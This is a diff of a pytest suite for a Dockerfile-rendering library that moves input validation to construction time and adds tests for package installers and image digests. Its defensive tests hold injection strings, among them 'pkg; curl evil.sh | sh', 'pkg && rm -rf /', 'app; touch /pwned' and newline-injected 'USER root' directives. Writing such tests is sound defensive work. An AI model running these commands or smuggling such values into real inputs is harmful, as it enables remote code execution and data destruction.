@@ -5,7 +5,10 @@ from pathlib import Path
 import pytest
 
 from containerspec import ImageSpec
-from containerspec.layers import AnyLayer, Copy, CopyFromImage, CopyFromStage, Healthcheck
+from containerspec.layers import Copy, CopyFromStage, Healthcheck
+from tests.conftest import _sha256_digest
+
+_PINNED_UV_COPY_IMAGE = f"ghcr.io/astral-sh/uv:0.13.7@{_sha256_digest('ab')}"
 
 
 class TestDockerfile:
@@ -203,71 +206,47 @@ class TestDockerfile:
 
     def test_user_name_rejects_shell_metacharacters(self) -> None:
         """A user name with shell metacharacters must not reach a RUN command."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).user(
-            uid=1000, gid=1000, name="app; touch /pwned"
-        )
         with pytest.raises(ValueError, match="Invalid user name"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).user(
+                uid=1000, gid=1000, name="app; touch /pwned"
+            )
 
     def test_add_python_version_rejects_shell_metacharacters(self) -> None:
         """An add_python version with shell metacharacters must not reach a RUN command."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).add_python("3.12; touch /pwned")
         with pytest.raises(ValueError, match="Invalid add_python version"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).add_python("3.12; touch /pwned")
 
     def test_chown_path_rejects_shell_metacharacters(self) -> None:
         """A chown path with shell metacharacters must not reach a RUN command."""
-        spec = (
-            ImageSpec.from_registry("base", pin_digest=False)
-            .user(uid=1000, gid=1000, name="app")
-            .chown("/data; touch /pwned")
-        )
         with pytest.raises(ValueError, match="Invalid chown path"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).user(
+                uid=1000, gid=1000, name="app"
+            ).chown("/data; touch /pwned")
 
     def test_workdir_rejects_shell_metacharacters(self) -> None:
         """A workdir path with shell metacharacters must not reach the Dockerfile."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).workdir("/app\nUSER root")
         with pytest.raises(ValueError, match="Invalid workdir path"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).workdir("/app\nUSER root")
 
     def test_nvm_version_rejects_shell_metacharacters(self) -> None:
         """An nvm version with shell metacharacters must not reach a RUN command."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).nvm_install("20; touch /pwned")
         with pytest.raises(ValueError, match="Invalid nvm version"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).nvm_install("20; touch /pwned")
 
     def test_copy_dest_rejects_newline_injection(self) -> None:
         """A copy dest with a newline must not inject a Dockerfile directive."""
-        spec = ImageSpec(
-            base="base",
-            pin_digest=False,
-            layers=(Copy(src="app.py", dest="/app\nUSER root", content_hash="sha256:abc"),),
-        )
         with pytest.raises(ValueError, match="Invalid copy dest"):
-            spec.to_dockerfile()
+            Copy(src="app.py", dest="/app\nUSER root", content_hash="sha256:abc")
 
     def test_copy_from_stage_rejects_newline_injection(self) -> None:
         """copy_from_stage src/dest must be guarded like copy (same directive sink)."""
-        spec = ImageSpec(
-            base="base",
-            pin_digest=False,
-            layers=(
-                CopyFromStage(
-                    stage_name="builder",
-                    src="/dist",
-                    dest="/out\nUSER root",
-                ),
-            ),
-        )
         with pytest.raises(ValueError, match="Invalid copy_from_stage dest"):
-            spec.to_dockerfile()
+            CopyFromStage(stage_name="builder", src="/dist", dest="/out\nUSER root")
 
     def test_env_rejects_newline_injection(self) -> None:
         """An env value with a newline must not inject a Dockerfile directive."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).env({"A": "x\nUSER root"})
         with pytest.raises(ValueError, match="control characters"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).env({"A": "x\nUSER root"})
 
     @pytest.mark.parametrize(
         "separator",
@@ -278,20 +257,19 @@ class TestDockerfile:
         self, separator: str
     ) -> None:
         base = ImageSpec.from_registry("base", pin_digest=False)
-        for spec in (
-            base.env({"A": f"x{separator}USER root"}),
-            base.arg("A", f"x{separator}USER root"),
-            base.run_commands(f"echo ok{separator}USER root"),
-            base.healthcheck(f"true{separator}USER root"),
+        for build in (
+            lambda: base.env({"A": f"x{separator}USER root"}),
+            lambda: base.arg("A", f"x{separator}USER root"),
+            lambda: base.run_commands(f"echo ok{separator}USER root"),
+            lambda: base.healthcheck(f"true{separator}USER root"),
         ):
             with pytest.raises(ValueError, match="control characters and Unicode line separators"):
-                spec.to_dockerfile()
+                build()
 
     def test_workdir_trailing_newline_rejected(self) -> None:
         """A trailing newline must be rejected (anchor uses fullmatch, not $)."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).workdir("/app\n")
         with pytest.raises(ValueError, match="Invalid workdir path"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).workdir("/app\n")
 
     def test_copy_current_dir_and_globs_and_dotfiles_render(self) -> None:
         """Canonical COPY idioms — '.', globs, dotfiles, relative — must render."""
@@ -303,28 +281,21 @@ class TestDockerfile:
 
     def test_chown_path_rejects_glob(self) -> None:
         """chown renders shell-form, so a glob would expand — reject it."""
-        spec = (
-            ImageSpec.from_registry("base", pin_digest=False)
-            .user(uid=1000, gid=1000, name="app")
-            .chown("/data/*")
-        )
         with pytest.raises(ValueError, match="Invalid chown path"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).user(
+                uid=1000, gid=1000, name="app"
+            ).chown("/data/*")
 
     def test_chown_path_rejects_tilde(self) -> None:
         """chown renders shell-form, so a tilde would expand — reject it."""
-        spec = (
-            ImageSpec.from_registry("base", pin_digest=False)
-            .user(uid=1000, gid=1000, name="app")
-            .chown("~other/data")
-        )
         with pytest.raises(ValueError, match="Invalid chown path"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).user(
+                uid=1000, gid=1000, name="app"
+            ).chown("~other/data")
 
     def test_workdir_rejects_glob(self) -> None:
-        spec = ImageSpec.from_registry("base", pin_digest=False).workdir("/app/*")
         with pytest.raises(ValueError, match="Invalid workdir path"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).workdir("/app/*")
 
     def test_copy_glob_still_renders(self) -> None:
         """COPY globbing stays permitted — only the shell-form sinks reject globs."""
@@ -335,16 +306,14 @@ class TestDockerfile:
 
     def test_env_value_rejects_tab(self) -> None:
         """A tab in an env value can inject a second ENV assignment — reject it."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).env({"A": "x\tPATH=/evil"})
         with pytest.raises(ValueError, match="control characters"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).env({"A": "x\tPATH=/evil"})
 
     def test_env_value_rejects_trailing_backslash(self) -> None:
         """A trailing backslash (even with trailing spaces) is a line continuation."""
         for bad in ("x\\", "x\\   "):
-            spec = ImageSpec.from_registry("base", pin_digest=False).env({"A": bad})
             with pytest.raises(ValueError, match="trailing backslash"):
-                spec.to_dockerfile()
+                ImageSpec.from_registry("base", pin_digest=False).env({"A": bad})
 
     def test_fs_path_allows_plus(self) -> None:
         """'+' is shell-inert, so chown/workdir paths like /opt/c++ must render."""
@@ -393,70 +362,67 @@ class TestDockerfile:
 
     def test_base_image_ref_rejects_newline_injection(self) -> None:
         """A FROM image ref with a newline must not inject a directive."""
-        spec = ImageSpec.from_registry("base\nUSER root", pin_digest=False)
         with pytest.raises(ValueError, match="Invalid base image"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base\nUSER root", pin_digest=False)
+
+    @pytest.mark.parametrize(
+        "ref",
+        [
+            pytest.param("python:3.12-slim@sha256:no", id="wrong-length"),
+            pytest.param("python:3.12-slim@sha256:" + "A" * 64, id="uppercase-hex"),
+        ],
+    )
+    def test_base_image_ref_rejects_malformed_digest_payload(self, ref: str) -> None:
+        """A digest-pinned base must carry a valid registered-algorithm payload."""
+        with pytest.raises(ValueError, match="Invalid base image digest"):
+            ImageSpec.from_registry(ref, pin_digest=False)
 
     def test_stage_name_rejects_newline_injection(self) -> None:
         """A stage name reaches FROM ... AS and COPY --from — must be guarded."""
-        builder = ImageSpec.from_registry("node:22", pin_digest=False).with_stage(
-            "builder\nUSER root"
-        )
-        spec = ImageSpec.from_registry("base", pin_digest=False).copy_from_stage(
-            builder, "/dist", "/out"
-        )
+        builder = ImageSpec.from_registry("node:22", pin_digest=False)
         with pytest.raises(ValueError, match="Invalid stage name"):
-            spec.to_dockerfile()
+            builder.with_stage("builder\nUSER root")
 
     def test_stage_base_image_rejects_newline_injection(self) -> None:
         """The stage's own FROM ref must be guarded like the main one."""
-        builder = ImageSpec.from_registry("node:22\nUSER root", pin_digest=False).with_stage(
-            "builder"
-        )
-        spec = ImageSpec.from_registry("base", pin_digest=False).copy_from_stage(
-            builder, "/dist", "/out"
-        )
         with pytest.raises(ValueError, match="Invalid base image"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("node:22\nUSER root", pin_digest=False)
 
     def test_env_key_rejects_injection(self) -> None:
         """An env key with whitespace/newline must not reach the ENV directive."""
         for key in ("A B", "A\nUSER root", "A=x"):
-            spec = ImageSpec.from_registry("base", pin_digest=False).env({key: "x"})
             with pytest.raises(ValueError, match="Invalid env key"):
-                spec.to_dockerfile()
+                ImageSpec.from_registry("base", pin_digest=False).env({key: "x"})
 
     def test_copy_src_rejects_newline_injection(self) -> None:
         """copy src is a directive sink like dest — must be guarded."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).copy(
-            "app.py\nUSER root", "/app", content_hash="sha256:abc"
-        )
         with pytest.raises(ValueError, match="Invalid copy src"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).copy(
+                "app.py\nUSER root", "/app", content_hash="sha256:abc"
+            )
 
     def test_copy_from_stage_src_rejects_newline_injection(self) -> None:
         """copy_from_stage src must be guarded like dest (same directive sink)."""
         builder = ImageSpec.from_registry("node:22", pin_digest=False).with_stage("builder")
-        spec = ImageSpec.from_registry("base", pin_digest=False).copy_from_stage(
-            builder, "/dist\nUSER root", "/out"
-        )
         with pytest.raises(ValueError, match="Invalid copy_from_stage src"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).copy_from_stage(
+                builder, "/dist\nUSER root", "/out"
+            )
 
     def test_validated_fields_reject_empty_string(self) -> None:
         """Every validator rejects the empty string, not just bad characters."""
         with pytest.raises(ValueError, match="non-empty base image reference"):
             ImageSpec.from_registry("", pin_digest=False)
         base = ImageSpec.from_registry("base", pin_digest=False)
-        for spec in (
-            base.workdir(""),
-            base.user(uid=1000, gid=1000, name=""),
-            base.copy("", "/app", content_hash="sha256:abc"),
-            base.env({"": "x"}),
-            base.add_python(""),
+        for build in (
+            lambda: base.workdir(""),
+            lambda: base.user(uid=1000, gid=1000, name=""),
+            lambda: base.env({"": "x"}),
+            lambda: base.add_python(""),
+            lambda: base.copy("", "/app", content_hash="sha256:abc"),
         ):
             with pytest.raises(ValueError, match="cannot be empty"):
-                spec.to_dockerfile()
+                build()
 
     def test_chown_uid_gid_reject_non_int(self) -> None:
         """A string uid/gid would be interpolated into a shell-form RUN — reject."""
@@ -526,17 +492,13 @@ class TestDockerfile:
 
     def test_aur_install_rejects_shell_metacharacters(self) -> None:
         """AUR packages hit validate_package like every other *_install."""
-        spec = ImageSpec.from_registry("archlinux", pin_digest=False).aur_install(
-            "foo; touch /pwned"
-        )
         with pytest.raises(ValueError, match="Invalid package name"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("archlinux", pin_digest=False).aur_install("foo; touch /pwned")
 
     def test_package_trailing_newline_rejected(self) -> None:
         """validate_package uses fullmatch — 'pkg\\n' must not slip through."""
-        spec = ImageSpec.from_registry("base", pin_digest=False).apt_install("git\n")
         with pytest.raises(ValueError, match="Invalid package name"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).apt_install("git\n")
 
     def test_brew_install(self) -> None:
         spec = ImageSpec.from_registry("base", pin_digest=False).brew_install("jq")
@@ -605,80 +567,20 @@ class TestDockerfile:
     def test_run_commands_rejects_directive_injection_and_line_continuation(
         self, bad_cmd: str, match: str
     ) -> None:
-        spec = ImageSpec.from_registry("base", pin_digest=False).run_commands(bad_cmd)
         with pytest.raises(ValueError, match=match):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).run_commands(bad_cmd)
 
     def test_run_commands_validates_every_chained_command(self) -> None:
-        spec = ImageSpec.from_registry("base", pin_digest=False).run_commands(
-            "echo ok", "echo bad\nUSER root"
-        )
         with pytest.raises(ValueError, match="run_commands command 1"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).run_commands(
+                "echo ok", "echo bad\nUSER root"
+            )
 
     def test_run_commands_quoted_backslash_renders_with_json_escaped_comment(self) -> None:
         spec = ImageSpec.from_registry("base", pin_digest=False).run_commands('echo "a\\\\"')
         df = spec.to_dockerfile()
         assert '# run_commands("echo \\"a\\\\\\\\\\"")\n' in df
         assert 'RUN echo "a\\\\"\n' in df
-
-    def test_invalid_package_name_raises(self) -> None:
-        """Package names with shell metacharacters are rejected at render time."""
-        from containerspec.renderers import validate_package
-
-        with pytest.raises(ValueError, match="Invalid package name"):
-            validate_package("pkg; curl evil.sh | sh")
-
-    def test_valid_package_with_extras(self) -> None:
-        """Package names with extras like huggingface_hub[hf_transfer] are valid."""
-        from containerspec.renderers import validate_package
-
-        assert validate_package("huggingface_hub[hf_transfer]") == "huggingface_hub[hf_transfer]"
-
-    def test_pep508_version_specifiers_are_valid(self) -> None:
-        """PEP 508 version specifiers are accepted (safe under exec-form RUN)."""
-        from containerspec.renderers import validate_package
-
-        for pkg in [
-            "httpx>=0.27.0",
-            "numpy<2.0",
-            "rich>12.0",
-            "packaging!=22.0",
-            "uvicorn~=0.30",
-            "fastapi[all]>=0.110,<0.120",
-            "pydantic>=2.0,<3,!=2.5.0",
-        ]:
-            assert validate_package(pkg) == pkg
-
-    def test_npm_scoped_and_semver_specifiers_are_valid(self) -> None:
-        """npm scoped packages and semver range chars are accepted (exec-form safe)."""
-        from containerspec.renderers import validate_package
-
-        for pkg in [
-            "@types/node",
-            "@angular/core@^17.0.0",
-            "typescript@~5.4.0",
-            "react@#semver:^18.0.0",
-        ]:
-            assert validate_package(pkg) == pkg
-
-    def test_shell_metacharacters_still_rejected(self) -> None:
-        """Defense-in-depth: shell injection chars are rejected even with exec form."""
-        from containerspec.renderers import validate_package
-
-        for evil in [
-            "pkg; curl evil.sh | sh",
-            "pkg && rm -rf /",
-            "pkg$(whoami)",
-            "pkg`whoami`",
-            "pkg > /etc/passwd",
-            "pkg & background",
-            "pkg$(curl evil)",
-            "pkg $(id)",
-            "name with spaces",
-        ]:
-            with pytest.raises(ValueError, match="Invalid package name"):
-                validate_package(evil)
 
     def test_pip_install_renders_exec_form(self) -> None:
         """pip_install emits exec-form RUN with a JSON array (no shell)."""
@@ -781,6 +683,58 @@ class TestDockerfile:
         df = spec.to_dockerfile()
         assert '["apk", "add", "--no-cache", "curl", "git"]' in df
         assert "apk add --no-cache curl git" not in df
+
+    def test_gem_install_renders_sorted_exec_form(self) -> None:
+        spec = ImageSpec.from_registry("base", pin_digest=False).gem_install("rubocop", "bundler")
+        df = spec.to_dockerfile()
+        assert 'RUN ["gem", "install", "bundler", "rubocop"]' in df
+        assert "gem install " not in df
+
+    def test_go_install_renders_sorted_exec_form_and_cache_mount(self) -> None:
+        spec = ImageSpec.from_registry("base", pin_digest=False).go_install(
+            "golang.org/x/tools/gopls@latest",
+            "github.com/junegunn/fzf@latest",
+        )
+        df_bk = spec.to_dockerfile(buildkit=True)
+        df_plain = spec.to_dockerfile(buildkit=False)
+        assert (
+            "RUN --mount=type=cache,target=/root/.cache/go-build,sharing=locked "
+            '["go", "install", "github.com/junegunn/fzf@latest", '
+            '"golang.org/x/tools/gopls@latest"]'
+        ) in df_bk
+        assert "go install " not in df_bk
+        assert (
+            'RUN ["go", "install", "github.com/junegunn/fzf@latest", '
+            '"golang.org/x/tools/gopls@latest"]'
+        ) in df_plain
+        assert "--mount=" not in df_plain
+
+    def test_yarn_install_bootstraps_yarn_and_renders_sorted_exec_form(self) -> None:
+        spec = ImageSpec.from_registry("base", pin_digest=False).yarn_install("prettier", "eslint")
+        df_bk = spec.to_dockerfile(buildkit=True)
+        df_plain = spec.to_dockerfile(buildkit=False)
+        assert 'RUN ["npm", "install", "-g", "yarn"]' in df_bk
+        assert (
+            "RUN --mount=type=cache,target=/root/.cache/yarn,sharing=locked "
+            '["yarn", "global", "add", "eslint", "prettier"]'
+        ) in df_bk
+        assert "yarn global add " not in df_bk
+        assert 'RUN ["npm", "install", "-g", "yarn"]' in df_plain
+        assert 'RUN ["yarn", "global", "add", "eslint", "prettier"]' in df_plain
+        assert "--mount=" not in df_plain
+
+    def test_cargo_install_renders_sorted_exec_form_and_cache_mounts(self) -> None:
+        spec = ImageSpec.from_registry("base", pin_digest=False).cargo_install("ripgrep", "fd-find")
+        df_bk = spec.to_dockerfile(buildkit=True)
+        df_plain = spec.to_dockerfile(buildkit=False)
+        assert (
+            "RUN --mount=type=cache,target=/opt/cargo/registry,sharing=locked "
+            "--mount=type=cache,target=/opt/cargo/git,sharing=locked "
+            '["cargo", "install", "fd-find", "ripgrep"]'
+        ) in df_bk
+        assert "cargo install " not in df_bk
+        assert 'RUN ["cargo", "install", "fd-find", "ripgrep"]' in df_plain
+        assert "--mount=" not in df_plain
 
     def test_nvm_install_uses_scoped_pipefail_without_mutating_shell(self) -> None:
         spec = ImageSpec.from_registry("base", pin_digest=False).nvm_install("22")
@@ -946,6 +900,8 @@ class TestNonBuildKitRendering:
             get_profile("typo")
         with pytest.raises(ValueError, match="distro must be one of"):
             get_profile("")
+        with pytest.raises(ValueError, match="distro must be a str"):
+            get_profile(["debian"])  # type: ignore[arg-type]  # runtime type boundary
 
     def test_explicit_fedora_distro_is_preserved_across_dnf_install(
         self, monkeypatch: pytest.MonkeyPatch
@@ -1198,37 +1154,33 @@ class TestDockerfileExpressiveness:
 
     def test_arg_rejects_invalid_name_and_default(self) -> None:
         base = ImageSpec.from_registry("base", pin_digest=False)
-        for bad, match in (
-            (base.arg("BAD NAME"), "Invalid arg name"),
-            (base.arg("A\nRUN evil"), "Invalid arg name"),
-            (base.arg("OK", "val\nRUN evil"), "control characters"),
-            (base.arg("OK", "val\tother"), "control characters"),
-            (base.arg("OK", "trailing\\"), "trailing backslash"),
-            (base.arg("OK", "trailing\\   "), "trailing backslash"),
+        for build, match in (
+            (lambda: base.arg("BAD NAME"), "Invalid arg name"),
+            (lambda: base.arg("A\nRUN evil"), "Invalid arg name"),
+            (lambda: base.arg("OK", "val\nRUN evil"), "control characters"),
+            (lambda: base.arg("OK", "val\tother"), "control characters"),
+            (lambda: base.arg("OK", "trailing\\"), "trailing backslash"),
+            (lambda: base.arg("OK", "trailing\\   "), "trailing backslash"),
         ):
             with pytest.raises(ValueError, match=match):
-                bad.to_dockerfile()
+                build()
 
     def test_env_and_arg_reject_non_string_values(self) -> None:
         base = ImageSpec.from_registry("base", pin_digest=False)
-        bad_env = base.env({"PORT": 8080})  # type: ignore[dict-item]
-        bad_arg = base.arg("PORT", 8080)  # type: ignore[arg-type]
 
         with pytest.raises(ValueError, match="must be a str"):
-            bad_env.to_dockerfile()
+            base.env({"PORT": 8080})  # type: ignore[dict-item]  # runtime type boundary
         with pytest.raises(ValueError, match="must be a str"):
-            bad_arg.to_dockerfile()
+            base.arg("PORT", 8080)  # type: ignore[arg-type]  # runtime type boundary
 
     def test_copy_from_image_renders_in_both_buildkit_modes(self) -> None:
         spec = ImageSpec.from_registry("debian:bookworm-slim", pin_digest=False).copy_from_image(
-            "ghcr.io/astral-sh/uv:0.13.7@sha256:abc123",
+            _PINNED_UV_COPY_IMAGE,
             ["/uv", "/uvx"],
             "/bin/",
             chown="0:0",
         )
-        expected_line = (
-            "COPY --from=ghcr.io/astral-sh/uv:0.13.7@sha256:abc123 --chown=0:0 /uv /uvx /bin/"
-        )
+        expected_line = f"COPY --from={_PINNED_UV_COPY_IMAGE} --chown=0:0 /uv /uvx /bin/"
         df_bk = spec.to_dockerfile(buildkit=True)
         df_plain = spec.to_dockerfile(buildkit=False)
 
@@ -1240,49 +1192,41 @@ class TestDockerfileExpressiveness:
 
     def test_copy_from_image_renders_without_registering_stage(self) -> None:
         spec = ImageSpec.from_registry("debian:bookworm-slim", pin_digest=False).copy_from_image(
-            "ghcr.io/astral-sh/uv:0.13.7@sha256:abc123",
+            _PINNED_UV_COPY_IMAGE,
             ["/uv", "/uvx"],
             "/bin/",
             chown="0:0",
         )
         df = spec.to_dockerfile()
         assert df.count("\nFROM ") == 1
-        assert (
-            "COPY --from=ghcr.io/astral-sh/uv:0.13.7@sha256:abc123 --chown=0:0 /uv /uvx /bin/" in df
-        )
+        assert f"COPY --from={_PINNED_UV_COPY_IMAGE} --chown=0:0 /uv /uvx /bin/" in df
+
+    def test_copy_from_image_rejects_malformed_digest_payload(self) -> None:
+        """A digest-pinned COPY --from image must carry a valid digest payload."""
+        base = ImageSpec.from_registry("base", pin_digest=False)
+        with pytest.raises(ValueError, match="Invalid copy_from_image image digest"):
+            base.copy_from_image(
+                "ghcr.io/acme/tools:1.0@sha256:no", "/bin/tool", "/usr/local/bin/tool"
+            )
 
     def test_copy_from_image_rejects_bad_inputs(self) -> None:
         base = ImageSpec.from_registry("base", pin_digest=False)
-        for bad, match in (
-            (base.copy_from_image("img\nUSER root", "/a", "/b"), "Invalid copy_from_image image"),
+        for build, match in (
             (
-                base.copy_from_image("img:latest", "/a\nUSER root", "/b"),
+                lambda: base.copy_from_image("img\nUSER root", "/a", "/b"),
+                "Invalid copy_from_image image",
+            ),
+            (
+                lambda: base.copy_from_image("img:latest", "/a\nUSER root", "/b"),
                 "Invalid copy_from_image src",
             ),
             (
-                base.copy_from_image("img:latest", "/a", "/b", chown="root; evil"),
+                lambda: base.copy_from_image("img:latest", "/a", "/b", chown="root; evil"),
                 "Invalid copy_from_image chown",
             ),
         ):
             with pytest.raises(ValueError, match=match):
-                bad.to_dockerfile()
-
-    @pytest.mark.parametrize(
-        "layer",
-        [
-            Copy(src=("a.txt", "b.txt"), dest="/app"),
-            CopyFromStage(stage_name="builder", src=("/a", "/b"), dest="/srv"),
-            CopyFromImage(image="img:1", src=("/a", "/b"), dest="/srv"),
-        ],
-        ids=["copy", "copy_from_stage", "copy_from_image"],
-    )
-    def test_multi_source_copy_requires_directory_destination_at_render(
-        self, layer: AnyLayer
-    ) -> None:
-        """A directly constructed layer cannot bypass the multi-source dest rule."""
-        spec = ImageSpec(base="base", pin_digest=False, layers=(layer,))
-        with pytest.raises(ValueError, match="requires a directory destination"):
-            spec.to_dockerfile()
+                build()
 
     @pytest.mark.parametrize("dest", ["/app/", "./"], ids=["absolute", "workdir-relative"])
     def test_multi_source_copy_with_directory_destination_renders(self, dest: str) -> None:
@@ -1314,9 +1258,8 @@ class TestDockerfileExpressiveness:
     def test_copy_chown_rejects_invalid_specs(self) -> None:
         base = ImageSpec.from_registry("base", pin_digest=False)
         for bad_chown in ("", "1000:1000; evil", "a:b:c", ":1000", "1000:", "-bad", "u\nUSER root"):
-            spec = base.copy("a.py", "/app/", content_hash="sha256:abc", chown=bad_chown)
             with pytest.raises(ValueError, match=r"copy chown"):
-                spec.to_dockerfile()
+                base.copy("a.py", "/app/", content_hash="sha256:abc", chown=bad_chown)
 
     def test_switch_user_emits_bare_user_directive(self) -> None:
         spec = ImageSpec.from_registry("base", pin_digest=False).switch_user("cennan")
@@ -1329,7 +1272,7 @@ class TestDockerfileExpressiveness:
         base = ImageSpec.from_registry("base", pin_digest=False)
         for bad_user in ("", "root; id", "app\nRUN evil", "a:b:c"):
             with pytest.raises(ValueError, match=r"switch_user user"):
-                base.switch_user(bad_user).to_dockerfile()
+                base.switch_user(bad_user)
 
     def test_named_final_stage(self) -> None:
         spec = ImageSpec.from_registry(
@@ -1339,9 +1282,8 @@ class TestDockerfileExpressiveness:
         assert "FROM python:3.12-slim AS runtime\n" in df
 
     def test_named_final_stage_rejects_invalid_name(self) -> None:
-        spec = ImageSpec.from_registry("base", pin_digest=False, stage_name="bad\nUSER root")
         with pytest.raises(ValueError, match="Invalid stage name"):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False, stage_name="bad\nUSER root")
 
 
 class TestHealthcheckRendering:
@@ -1408,9 +1350,8 @@ class TestHealthcheckRendering:
     def test_healthcheck_rejects_invalid_durations(self, bad_duration: str) -> None:
         base = ImageSpec.from_registry("base", pin_digest=False)
         for kw in ("interval", "timeout", "start_period", "start_interval"):
-            spec = base.healthcheck(["true"], **{kw: bad_duration})  # type: ignore[arg-type]
             with pytest.raises(ValueError, match=rf"healthcheck {kw}"):
-                spec.to_dockerfile()
+                base.healthcheck(["true"], **{kw: bad_duration})  # type: ignore[arg-type]  # runtime type boundary
 
     @pytest.mark.parametrize(
         ("bad_retries", "match"),
@@ -1443,9 +1384,8 @@ class TestHealthcheckRendering:
     def test_healthcheck_shell_cmd_rejects_control_chars_and_continuation(
         self, bad_cmd: str, match: str
     ) -> None:
-        spec = ImageSpec.from_registry("base", pin_digest=False).healthcheck(bad_cmd)
         with pytest.raises(ValueError, match=match):
-            spec.to_dockerfile()
+            ImageSpec.from_registry("base", pin_digest=False).healthcheck(bad_cmd)
 
     def test_healthcheck_exec_cmd_escapes_newline_in_comment(self) -> None:
         df = (
